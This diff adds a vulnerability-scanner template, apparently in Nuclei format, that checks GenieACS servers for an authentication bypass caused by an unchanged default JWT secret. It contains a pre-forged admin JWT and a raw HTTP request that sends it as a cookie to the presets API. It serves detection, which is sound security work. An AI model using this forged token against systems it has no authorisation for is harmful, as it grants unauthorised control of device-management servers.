@@ -1,0 +1,48 @@
+id: genieacs-default-jwt
+name: GenieACS - Authentication Bypass (Default JWT Secret)
+author: DhiyaneshDK,pussycat0x
+severity: high
+description: GenieACS, an Auto Configuration Server (ACS) for TR-069 enabled routers and similar devices, is vulnerable to authentication bypass due to the use of a default JWT secret. During installation, if the default JWT secret "secret" is not changed, an attacker can create a JWT token, sign it, and use this token to log into the GenieACS UI interface. The attack is carried out by setting a cookie named "genieacs-ui-jwt" with its value being the JWT token.
+tags:
+- misconfig
+- jwt
+- genieacs
+- default-jwt
+- vuln
+- nuclei
+references:
+- https://0x00sec.org/t/genieacs-and-the-tale-of-default-jwt-secret/32738
+info:
+  cwe-id: CWE-798
+  imported-from: nuclei
+variables:
+  cookie_name: genieacs-ui-jwt
+  default_jwt_secret: eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwiYXV0aE1ldGhvZCI6ImxvY2FsIiwiaWF0IjoxNzgyNTc0NDEyfQ.y2JaygP5n4WBYQ_dytgS0qet0b6KvtT31UJWqee4L6c
+requests:
+- raw:
+  - 'GET /api/presets/?filter=true HTTP/1.1
+
+    Host: {{Host}}
+
+    Accept: application/json, text/*
+
+    Cookie: genieacs-ui-jwt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFkbWluIiwiYXV0aE1ldGhvZCI6ImxvY2FsIiwiaWF0IjoxNzgyNTc0NDEyfQ.y2JaygP5n4WBYQ_dytgS0qet0b6KvtT31UJWqee4L6c
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"provision":'
+    - '"provisionArgs":'
+  - type: word
+    part: header
+    words:
+    - application/json
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
